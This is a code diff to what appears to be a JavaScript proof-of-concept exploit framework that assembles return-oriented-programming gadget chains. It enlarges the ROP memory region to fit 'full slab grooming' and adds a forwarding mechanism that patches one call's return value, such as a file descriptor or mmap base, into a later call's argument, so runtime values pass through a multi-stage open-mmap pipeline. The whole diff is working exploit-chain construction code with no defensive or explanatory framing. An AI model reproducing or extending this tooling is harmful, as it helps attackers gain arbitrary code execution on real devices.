@@ -1,6 +1,10 @@
 //#region Constants
 const ROP_H = 0x4000;
-const ROP_LIMIT = ROP_H + 0x1800;
+// ROP region runs from backing+0x4000 up to just below RESULT_OFF (0xc000). STAGE_READ_TEST (0x8000) is
+// BOOT-ONLY (boot.js:332-335 read-test during stage location; never touched in poc_run), and nothing else
+// occupies 0x8000..0xc000 at run time, so the chain may safely cross 0x8000. 2026-12-09: raised the ceiling
+// 0x3e00->0x7c00 (~15.8KB -> ~31.7KB, ~210 calls) to fit full slab grooming without a child-thread ROP.
+const ROP_LIMIT = ROP_H + 0xf800;   // 0x13c00; RESULT_OFF raised to 0x14000 (2026-12-10: ~2x for big exhaust prime)
 const PIVOT_BUF = 0x380;
 const PIVOT_BUF_ARG = 0x388;
 const CHAIN_SENTINEL_LO = 0xdeadbeef;
@@ -34,6 +38,7 @@ function build_call_sequence(stage, targets, calls, c1, results) {
     if (results) n += 3; // result store: pop_rdi pair + store_rax
     if (call && call.socket) n += 3 * dependents.length; // one fd store per dependent
     if (call && Array.isArray(call.store_abs)) n += 3 * call.store_abs.length; // store rax to each absolute slot
+    if (call && Array.isArray(call.forward)) n += 3 * call.forward.length; // store rax into a named consumer's arg immediate
     return n;
   };
   const starts = new Array(calls.length);
@@ -42,8 +47,9 @@ function build_call_sequence(stage, targets, calls, c1, results) {
     starts[i] = acc;
     acc += words_per_call(calls[i]) * 8;
   }
-  // arg0 immediate of a call = word index 3 (pop_rax,imm,pop_rdi,[imm]).
-  const fd_imm_offset = (index) => starts[index] + 3 * 8;
+  // argN immediate of a call = word index 3 + 2*N (pop_rax,imm, then pop_regN,imm pairs).
+  const arg_imm_offset = (index, arg) => starts[index] + (3 + 2 * arg) * 8;
+  const fd_imm_offset = (index) => arg_imm_offset(index, 0);
 
   let cursor = 0;
   const emit = (q) => {
@@ -76,6 +82,19 @@ function build_call_sequence(stage, targets, calls, c1, results) {
     if (call && Array.isArray(call.store_abs)) {
       for (const addr of call.store_abs) {
         emit_pair(targets.pop_rdi, to_bigint(addr));
+        emit(targets.store_rax);
+      }
+    }
+    // generalized forwarding: store this call's rax (an fd, an mmap base, ...) into
+    // the argN immediate of a later consumer call, named by object reference. Lets a
+    // runtime value flow through a multi-stage pipeline (open -> mmap arg4 -> map arg0)
+    // that single-fd {socket}/{fd} arg0 forwarding cannot express. Producer must
+    // precede the consumer in `calls` so the patch lands before the consumer runs.
+    if (call && Array.isArray(call.forward)) {
+      for (const f of call.forward) {
+        const ti = calls.indexOf(f.to);
+        if (ti < 0) throw new Error('FORWARD_TARGET');
+        emit_pair(targets.pop_rdi, stage.backing + ROP_H + arg_imm_offset(ti, f.arg | 0));
         emit(targets.store_rax);
       }
     }
